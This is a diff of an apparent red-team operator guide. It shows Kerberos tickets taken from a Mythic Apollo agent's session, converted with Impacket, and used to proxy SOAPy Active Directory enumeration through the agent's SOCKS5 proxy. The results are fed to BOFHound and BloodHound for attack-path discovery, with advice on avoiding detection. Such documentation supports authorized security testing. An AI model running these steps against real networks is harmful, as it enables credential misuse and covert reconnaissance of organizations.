@@ -15,8 +15,7 @@ Updating Sleep to 0
 To proxy data through the agent using `proxychains4`, the `/etc/proxychains4.conf` file will need to be modified. Modify the last line to use the `socks5` protocol and to route through the Mythic teamserver on the dedicated port opened for the proxy.
 
 ```
-┌──(kali㉿LG-kali)-[~]
-└─$ sudo vim /etc/proxychains4.conf 
+operator@operator-vm:~$ sudo vim /etc/proxychains4.conf 
 
 [ProxyList]
 # add proxy here ...
@@ -41,11 +40,9 @@ Extract Kerberos tickets from the current session. For best opsec, use a BOF whi
 
 Copy the ticket from the teamserver, and base64 decode it on the system being used to execute SOAPy. Once the ticket has been decoded to `kirbi` format, convert it to `ccache` format to be used with SOAPy.
 ```
-┌──(kali㉿LG-kali)-[~]
-└─$ echo 'doIFnjCCBZqgAwIBBaEDAgEWooIEoTCCBJ1hggSZMIIElaA...[snip]...ET01BSU4=' | base64 -d > ticket.kirbi
+operator@operator-vm:~$ echo 'doIFnjCCBZqgAwIBBaEDAgEWooIEoTCCBJ1hggSZMIIElaA...[snip]...ET01BSU4=' | base64 -d > ticket.kirbi
                                                                                                                                                                               
-┌──(kali㉿LG-kali)-[~]
-└─$ ticketConverter.py ./ticket.kirbi ticket.ccache
+operator@operator-vm:~$ ticketConverter.py ./ticket.kirbi ticket.ccache
 Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies 
 
 [*] converting kirbi to ccache...
@@ -54,12 +51,12 @@ Impacket v0.13.0 - Copyright Fortra, LLC and its affiliated companies
 
 Proxy SOAPy collection through the SOCKS5 proxy running on the Apollo agent using the Kerberos ticket, bypassing the requirement to hold a plaintext password or NT hash for the current user. Any query or action can be run through this proxy, as an example: the query of computer accounts in AD is used. Constrained queries are recommended for opsec purposes, see the operational blog [here](https://specterops.io/blog/2025/07/25/make-sure-to-use-soapy-an-operators-guide-to-stealthy-ad-collection-using-adws/) for more information. 
 ```
-┌──(kali㉿LG-kali)-[~]
-└─$ KRB5CCNAME=ticket.ccache proxychains4 SOAPy -k ludus.domain/'domainuser'@dc01.ludus.domain -q '(objectclass=computer)' | tee data/computers.log
+operator@operator-vm:~$ KRB5CCNAME=ticket.ccache proxychains4 SOAPy -k ludus.domain/'domainuser'@dc01.ludus.domain -q '(objectclass=computer)'
 [proxychains] config file found: /etc/proxychains4.conf
 [proxychains] preloading /usr/lib/x86_64-linux-gnu/libproxychains.so.4
 [proxychains] DLL init: proxychains-ng 4.17
 
+ 
   ____   ___    _    ____        
  / ___| / _ \  / \  |  _ \ _   _ 
  \___ \| | | |/ _ \ | |_) | | | |
@@ -71,28 +68,25 @@ v1.0.0
 github.com/jlevere
 
 [*] Connecting to dc01.ludus.domain for resource:Enumeration
-[proxychains] Strict chain  ...  127.0.0.1:7010  ...  dc01.ludus.domain:9389  ...  OK
-[proxychains] Strict chain  ...  127.0.0.1:7010  ...  dc01.ludus.domain:88  ...  OK
-[*] Using query: (objectclass=computer)
+[*] Using query: (objectClass=computer)
 [*] Using distingushedName: DC=ludus,DC=domain
---------------------
-rIDSetReferences: CN=RID Set,CN=DC01,OU=Domain Controllers,DC=ludus,DC=domain
-logonCount: 1229
-codePage: 0
-objectCategory: CN=Computer,CN=Schema,CN=Configuration,DC=ludus,DC=domain
-msDFSR-ComputerReferenceBL: CN=DC01,CN=Topology,CN=Domain System Volume,CN=DFSR-GlobalSettings,CN=System,DC=ludus,DC=domain
-isCriticalSystemObject: TRUE
-operatingSystem: Windows Server 2022 Standard Evaluation
-localPolicyFlags: 0
-instanceType: 4
-nTSecurityDescriptor: AQAEjBAJAAAsCQAAAAAAABQAAAAEAPwILgAAAAUASAAgAAAAAwAAABAgIF+ledARkCAAwE/C1M+Gepa/5g3QEaKFAKoAMEniAQUAAAAAAAUVAAAAwT4rtvtVUeMDdzCgAAIAAAUASAAgAAAAAwAAAFB5lr/mDdARooUAqgAwSeKGepa...[snip]...
+[*] Collecting ADWS data into .soapy_data; use --show to print BOFHound-compatible output
+[*] Collecting ADWS data: 15 unique objects saved (+15 new this page; 15 received across 1 pages)
+[*] Base ADWS collection complete: 15 objects; collecting ranged attribute values
+[+] ADWS data collection complete: 15 objects saved to .soapy_data; run SOAPy --show
+
 ```
+
+Use `SOAPy --show` to output the BOFHound compatible JSON data and redirect it to a file.
+```
+operator@operator-vm:~$ SOAPy --show > dump.log
+```
+
 
 Once this data has been saved, [Matt Creel’s BOFHound project](https://github.com/coffeegist/bofhound) can be used to transform it to BloodHound compatible data which can then be uploaded to BloodHound for attack path discovery. Data can be collected over time, making it less likely to be detected while gathering data. 
 
 ```
-┌──(kali㉿LG-kali)-[~]
-└─$ bofhound -i data --zip
+operator@operator-vm:~$ bofhound -i dump.log --zip
 
  _____________________________ __    __    ______    __    __   __   __   _______
 |   _   /  /  __   / |   ____/|  |  |  |  /  __  \  |  |  |  | |  \ |  | |       \
